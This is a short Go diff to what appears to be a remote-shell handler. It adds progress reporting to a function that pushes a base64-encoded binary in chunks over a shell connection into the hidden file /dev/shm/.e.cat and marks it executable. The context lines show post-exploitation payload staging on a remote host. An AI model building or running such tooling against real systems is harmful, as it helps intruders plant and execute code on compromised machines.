@@ -361,6 +361,8 @@ func interactiveInject(s *netShell, conn net.Conn, execMode bool) {
 	remote := "/dev/shm/.e.cat"
 	token := randToken()
 	done := "DONE_" + token
+	total := int64(len(b64))
+	var sent int64
 
 	go func() {
 		remoteWrite(s, conn, "rm -f "+remote+"\n")
@@ -371,13 +373,17 @@ func interactiveInject(s *netShell, conn net.Conn, execMode bool) {
 				end = len(b64)
 			}
 			remoteWrite(s, conn, b64[i:end]+"\n")
+			sent = int64(end)
+			printProgress(sent, total, "inject")
 		}
 		remoteWrite(s, conn, "\x04\n")
 		remoteWrite(s, conn, "chmod +x "+remote+" && echo "+done+"\n")
 	}()
 	if _, ok := waitMarker(s, conn, done, 300*time.Second, nil); ok {
+		fmt.Println()
 		info("inject: e.cat loaded into RAM at %s", remote)
 	} else {
+		fmt.Println()
 		warn("inject: timed out waiting for remote")
 	}
 }
